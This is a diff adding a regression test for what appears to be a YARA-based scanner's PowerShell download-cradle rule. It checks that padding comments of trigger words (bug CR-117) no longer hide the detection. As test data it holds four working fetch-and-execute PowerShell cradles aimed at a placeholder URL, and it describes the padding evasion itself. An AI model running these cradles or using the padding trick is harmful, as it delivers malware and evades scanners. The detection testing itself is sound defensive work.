@@ -145,6 +145,25 @@ def test_letters_of_a_picture_are_no_action_of_a_pdf(engine, tmp_path, text):
     assert "PDF_AutoLaunch_Action" not in _rules(engine, tmp_path, b"%PDF-1.6\n" + text)
 
 
+WORDS = "DownloadString DownloadData Invoke-WebRequest FromBase64String DownloadFile powershell"
+COMMANDS = [
+    f"powershell -w hidden -c \"$a=(New-Object Net.WebClient).DownloadString({URL});&([scriptblock]::Create($a))\"",
+    f"powershell -c \"(New-Object Net.WebClient).DownloadString({URL})|iex\"",
+    f"powershell (New-Object Net.WebClient).DownloadFile({URL},$p); Start-Process $p",
+    f"powershell (New-Object Net.WebClient).DownloadFile({URL},'a.exe')",
+]
+
+
+@pytest.mark.parametrize("command", COMMANDS, ids=["hidden", "iex", "start", "program"])
+@pytest.mark.parametrize("words", [
+    WORDS, WORDS + " -w hidden", WORDS + " iex", WORDS + " start-process", WORDS + " .exe'"],
+    ids=["downloads", "hidden", "iex", "start", "program"])
+def test_words_in_front_of_a_cradle_do_not_hide_it(engine, tmp_path, command, words):
+    """CR-117: 31 copies of the words in a comment were enough, only the first 30 were looked at."""
+    comment = "".join(f"# {w}\n" + "-" * 600 + "\n" for w in words.split(" ") * 31)
+    assert "PowerShell_Download_Cradle" in _rules(engine, tmp_path, (comment + command).encode())
+
+
 def test_every_public_rule_has_a_test():
     names = {line.split()[1] for p in RULES.glob("*.yar")
              for line in p.read_text(encoding="utf-8").splitlines() if line.startswith("rule ")}
